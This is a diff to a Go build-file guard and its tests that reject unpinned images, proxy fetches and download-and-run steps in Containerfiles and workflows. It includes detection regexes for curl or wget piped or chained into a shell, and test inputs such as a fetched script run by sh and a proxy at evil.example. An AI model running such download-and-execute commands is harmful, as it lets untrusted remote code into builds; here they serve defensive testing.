@@ -18,7 +18,7 @@ import (
 // Containerfiles are STRICT: images come from harbor.tftsr.com by digest, the Go modules from the vendor tree of a Harbor image
 // pinned by digest, tools from a Harbor image pinned by digest, and the Go proxy is off.
 
-const harborHost = "harbor.tftsr.com/"
+const harborHost = "harbor.tftsr.com/osbc-build/"
 
 var (
 	shaRef      = regexp.MustCompile(`@sha256:[0-9a-f]{64}$`)
@@ -33,10 +33,16 @@ var (
 		{regexp.MustCompile(`(^|[\s;&|(])go\s+get\b`), "go get"},
 		{regexp.MustCompile(`\b(curl|wget)\b[^\n]*\|\s*(sudo\s+)?(ba|z|da)?sh\b`), "a download piped into a shell"},
 		{regexp.MustCompile(`\b(curl|wget)\b[^\n]*\|\s*(sudo\s+)?(python3?|perl)\b`), "a download piped into an interpreter"},
+		{regexp.MustCompile(`\b(curl|wget)\b[^\n]*(&&|;)\s*(sudo\s+)?(ba|z|da)?sh\b`), "a download run by a shell"},
+		{regexp.MustCompile(`(?i)^\s*ADD\s+(--\S+\s+)*https?://`), "ADD of a URL"},
 		{regexp.MustCompile(`\bpip3?\s+install\b`), "pip install"},
 		{regexp.MustCompile(`\bnpm\s+(install|i|ci)\b`), "npm install"},
 	}
-	goproxyValue = regexp.MustCompile(`GOPROXY[=:]\s*["']?([^\s"';]+)`)
+	goModDownload = regexp.MustCompile(`\bgo\s+mod\s+download\b`)
+	goproxyValue  = regexp.MustCompile(`GOPROXY(?:[=:]\s*|\s+)["']?([^\s"';]+)`)
+
+	// the one line that may use the Go proxy: the public build's way to make the module tree (every module is checked against go.sum)
+	sanctionedPublic = "RUN GOTOOLCHAIN=local GOFLAGS=-mod=readonly GOSUMDB=off GOPROXY=https://proxy.golang.org go mod vendor # public-build-only"
 )
 
 // checkBuildFile returns what a Dockerfile, Containerfile, workflow or Makefile does that lets an input in from outside the owner's
@@ -54,11 +60,17 @@ func checkBuildFile(text string, strict bool) []string {
 				bad = append(bad, u.why+": "+trim)
 			}
 		}
-		if m := goproxyValue.FindStringSubmatch(l); m != nil && strict && m[1] != "off" && !strings.HasSuffix(trim, "# public-build-only") {
+		if trim == sanctionedPublic {
+			continue
+		}
+		if m := goproxyValue.FindStringSubmatch(l); m != nil && strict && m[1] != "off" {
 			bad = append(bad, "GOPROXY other than off in a strict build: "+trim)
 		}
-		if strict && strings.Contains(l, "GOFLAGS") && strings.Contains(l, "-mod=mod") {
+		if strict && strings.Contains(l, "-mod=mod") {
 			bad = append(bad, "-mod=mod lets the build add modules: "+trim)
+		}
+		if strict && goModDownload.MatchString(l) {
+			bad = append(bad, "go mod download fetches modules: "+trim)
 		}
 	}
 	return bad
@@ -81,6 +93,9 @@ func checkImages(text string) []string {
 		}
 	}
 	for _, l := range strings.Split(text, "\n") {
+		if i := strings.Index(l, " #"); i >= 0 {
+			l = l[:i]
+		}
 		f := strings.Fields(l)
 		switch {
 		case len(f) >= 2 && strings.EqualFold(f[0], "FROM"):
@@ -145,6 +160,12 @@ func TestTheBuildFileGuardRejectsWhatItMust(t *testing.T) {
 		"the public proxy":        "ENV GOPROXY=https://proxy.golang.org\n",
 		"a direct proxy":          "      GOPROXY: direct\n",
 		"mod=mod":                 "ENV GOFLAGS=-mod=mod\n",
+		"a bare -mod=mod":         "RUN go build -mod=mod ./...\n",
+		"proxy, space form":       "ENV GOPROXY https://proxy.golang.org\n",
+		"curl -o then sh":         "RUN curl -fsSLo /tmp/i.sh https://example.com/i.sh && sh /tmp/i.sh\n",
+		"ADD of a URL":            "ADD https://example.com/x.tgz /opt/\n",
+		"go mod download":         "RUN go mod download\n",
+		"a copied exemption":      "RUN GOPROXY=https://evil.example go mod vendor # public-build-only\n",
 	} {
 		if len(checkBuildFile(text, true)) == 0 {
 			t.Errorf("the guard accepts %s", name)
@@ -154,7 +175,7 @@ func TestTheBuildFileGuardRejectsWhatItMust(t *testing.T) {
 		"a comment":           "# never go install foo@v1 here\n",
 		"the proxy off":       "ENV GOPROXY=off\n",
 		"a quoted proxy off":  "      GOPROXY: \"off\"\n",
-		"the sanctioned line": "RUN GOPROXY=https://proxy.golang.org go mod vendor # public-build-only\n",
+		"the sanctioned line": sanctionedPublic + "\n",
 		"go mod vendor":       "RUN go mod vendor\n",
 	} {
 		if bad := checkBuildFile(text, true); len(bad) != 0 {
@@ -168,13 +189,14 @@ func TestTheBuildFileGuardRejectsWhatItMust(t *testing.T) {
 }
 
 func TestTheImageGuardRejectsWhatItMust(t *testing.T) {
-	good := harborHost + "dockerhub/library/golang:1.27.5@sha256:" + strings.Repeat("a", 64)
+	good := harborHost + "golang:1.27.5@sha256:" + strings.Repeat("a", 64)
 	for name, text := range map[string]string{
 		"an unpinned FROM":       "FROM golang:1.27\n",
-		"a tag-only Harbor FROM": "FROM " + harborHost + "dockerhub/library/golang:1.27.5\n",
+		"a tag-only Harbor FROM": "FROM " + harborHost + "golang:1.27.5\n",
 		"a pinned upstream FROM": "FROM golang:1.27@sha256:" + strings.Repeat("b", 64) + "\n",
 		"an unpinned ARG":        "ARG GO_IMAGE=golang:1.27\n",
 		"an unpinned image key":  "    container:\n      image: golang:1.27-bookworm\n",
+		"a commented bad image":  "      image: golang:1.27-bookworm # pinned later\n",
 		"a pinned non-Harbor":    "      image: golang:1.27-bookworm@sha256:" + strings.Repeat("c", 64) + "\n",
 	} {
 		if len(checkImages(text)) == 0 {
@@ -182,11 +204,12 @@ func TestTheImageGuardRejectsWhatItMust(t *testing.T) {
 		}
 	}
 	for name, text := range map[string]string{
-		"Harbor, pinned": "ARG GO_IMAGE=" + good + "\nFROM ${GO_IMAGE} AS tools\n",
-		"scratch":        "FROM scratch AS x\n",
-		"a stage":        "FROM " + good + " AS a\nFROM a AS b\n",
-		"a local image":  "ARG KAMAILIO_IMAGE=osbc-kamailio:dev\nFROM ${KAMAILIO_IMAGE}\n",
-		"no default":     "ARG PRODUCT_IMAGE\nFROM ${PRODUCT_IMAGE}\n",
+		"Harbor, pinned":         "ARG GO_IMAGE=" + good + "\nFROM ${GO_IMAGE} AS tools\n",
+		"a commented good image": "      image: " + good + " # the Go image\n",
+		"scratch":                "FROM scratch AS x\n",
+		"a stage":                "FROM " + good + " AS a\nFROM a AS b\n",
+		"a local image":          "ARG KAMAILIO_IMAGE=osbc-kamailio:dev\nFROM ${KAMAILIO_IMAGE}\n",
+		"no default":             "ARG PRODUCT_IMAGE\nFROM ${PRODUCT_IMAGE}\n",
 	} {
 		if bad := checkImages(text); len(bad) != 0 {
 			t.Errorf("the guard rejects %s: %v", name, bad)
@@ -239,10 +262,11 @@ func TestTheModuleImageIsPinnedAndMatchesGoSum(t *testing.T) {
 		t.Errorf("packaging/modules.digest says go.sum is %s but it is %s: build and push the module image of the new go.sum (docs/BUILD-INPUTS.md) and update the file", kv["go_sum"], want)
 	}
 	if !digestValue.MatchString(kv["digest"]) {
-		t.Errorf("packaging/modules.digest: digest %q is not a sha256 digest", kv["digest"])
+		t.Errorf("packaging/modules.digest: digest %q is not a sha256 digest (PENDING is a draft state: the module image of this go.sum must be pushed to Harbor and its digest written here before the change can be merged)", kv["digest"])
+		return
 	}
-	if !strings.HasPrefix(kv["image"], harborHost+"tftsr/") || strings.ContainsAny(kv["image"], "@:") && !strings.Contains(kv["image"], harborHost) {
-		t.Errorf("packaging/modules.digest: image %q is not in the Harbor project tftsr", kv["image"])
+	if !strings.HasPrefix(kv["image"], harborHost) || strings.ContainsAny(kv["image"], "@:") && !strings.Contains(kv["image"], harborHost) {
+		t.Errorf("packaging/modules.digest: image %q is not in the Harbor project osbc-build", kv["image"])
 	}
 	cf := read(t, "packaging/sbc/Containerfile")
 	if !strings.Contains(cf, "\nARG MODULES_IMAGE="+kv["image"]+"@"+kv["digest"]+"\n") {
@@ -255,11 +279,11 @@ func TestTheToolsImageIsPinnedAndMatchesTheToolsModule(t *testing.T) {
 	if want := hex12(read(t, "tools/go.mod"), read(t, "tools/go.sum")); kv["tools_sum"] != want {
 		t.Errorf("packaging/tools.digest says tools/go.mod+go.sum are %s but they are %s: rebuild the tools image (docs/BUILD-INPUTS.md) and update the file", kv["tools_sum"], want)
 	}
-	if kv["digest"] != "PENDING" && !digestValue.MatchString(kv["digest"]) {
-		t.Errorf("packaging/tools.digest: digest %q is neither PENDING nor a sha256 digest", kv["digest"])
+	if !digestValue.MatchString(kv["digest"]) {
+		t.Errorf("packaging/tools.digest: digest %q is not a sha256 digest (PENDING is a draft state: the tools image must be pushed to Harbor and its digest written here before the change can be merged)", kv["digest"])
 	}
-	if !strings.HasPrefix(kv["image"], harborHost+"tftsr/") {
-		t.Errorf("packaging/tools.digest: image %q is not in the Harbor project tftsr", kv["image"])
+	if !strings.HasPrefix(kv["image"], harborHost) {
+		t.Errorf("packaging/tools.digest: image %q is not in the Harbor project osbc-build", kv["image"])
 	}
 }
 
@@ -289,7 +313,7 @@ func TestTheContainerfileBuildsOnlyFromTheVendorTreeOfTheHarborImage(t *testing.
 		}
 	}
 	// the public build's way in is marked, and is the only use of the proxy
-	if n := strings.Count(cf, "# public-build-only"); n != 1 {
+	if n := strings.Count(cf, "# public-build-only"); n != 1 || !strings.Contains(cf, "\n"+sanctionedPublic+"\n") {
 		t.Errorf("packaging/sbc/Containerfile has %d public-build-only lines, want exactly 1", n)
 	}
 }
@@ -298,7 +322,7 @@ func TestTheContainerfileBuildsOnlyFromTheVendorTreeOfTheHarborImage(t *testing.
 // `docker build` use the same inputs; BUILD_INPUTS=public only strips the Harbor prefix (the GitHub runners cannot reach Harbor).
 func TestTheMakefileAndTheContainerfilesAgreeOnTheBaseImages(t *testing.T) {
 	mk := read(t, "Makefile")
-	ref := regexp.MustCompile(`harbor\.tftsr\.com/dockerhub/library/[a-z]+:[0-9.]+@sha256:[0-9a-f]{64}`)
+	ref := regexp.MustCompile(`harbor\.tftsr\.com/osbc-build/[a-z]+:[0-9.]+@sha256:[0-9a-f]{64}`)
 	for _, c := range []struct{ makeVar, file, arg string }{
 		{"GO_IMAGE", "packaging/sbc/Containerfile", "GO_IMAGE"},
 		{"ROCKY_IMAGE", "packaging/kamailio/Containerfile", "ROCKY_IMAGE"},
@@ -318,7 +342,7 @@ func TestTheMakefileAndTheContainerfilesAgreeOnTheBaseImages(t *testing.T) {
 func TestTheGiteaWorkflowsAreStrictAndGateOnVulnerabilities(t *testing.T) {
 	ci := read(t, ".gitea/workflows/ci.yml")
 	for _, must := range []string{
-		"image: " + harborHost + "dockerhub/library/golang:",
+		"image: " + harborHost + "golang:",
 		"username: ${{ secrets.HARBOR_PULL_USER }}",
 		"password: ${{ secrets.HARBOR_PULL_PASSWORD }}",
 		"GOFLAGS: -mod=vendor",
@@ -370,7 +394,7 @@ func TestTheGitHubWorkflowGatesOnVulnerabilitiesWithoutHarbor(t *testing.T) {
 func TestCIStopsClearlyWhenAToolsDigestIsMissing(t *testing.T) {
 	dir := t.TempDir()
 	for name, body := range map[string]string{
-		"tools.digest":   "tools_sum=" + hex12(read(t, "tools/go.mod"), read(t, "tools/go.sum")) + "\nimage=harbor.tftsr.com/tftsr/osbc-gotools\ndigest=PENDING\n",
+		"tools.digest":   "tools_sum=" + hex12(read(t, "tools/go.mod"), read(t, "tools/go.sum")) + "\nimage=harbor.tftsr.com/osbc-build/osbc-gotools\ndigest=PENDING\n",
 		"modules.digest": read(t, "packaging/modules.digest"),
 	} {
 		if err := os.WriteFile(filepath.Join(dir, name), []byte(body), 0o600); err != nil {
@@ -392,7 +416,7 @@ func TestCIStopsClearlyWhenAToolsDigestIsMissing(t *testing.T) {
 
 func TestCIStopsWhenTheModuleImageIsNotTheOneOfThisGoSum(t *testing.T) {
 	dir := t.TempDir()
-	body := "go_sum=000000000000\nimage=harbor.tftsr.com/tftsr/osbc-gomod\ndigest=sha256:" + strings.Repeat("a", 64) + "\n"
+	body := "go_sum=000000000000\nimage=harbor.tftsr.com/osbc-build/osbc-gomod\ndigest=sha256:" + strings.Repeat("a", 64) + "\n"
 	if err := os.WriteFile(filepath.Join(dir, "modules.digest"), []byte(body), 0o600); err != nil {
 		t.Fatal(err)
 	}
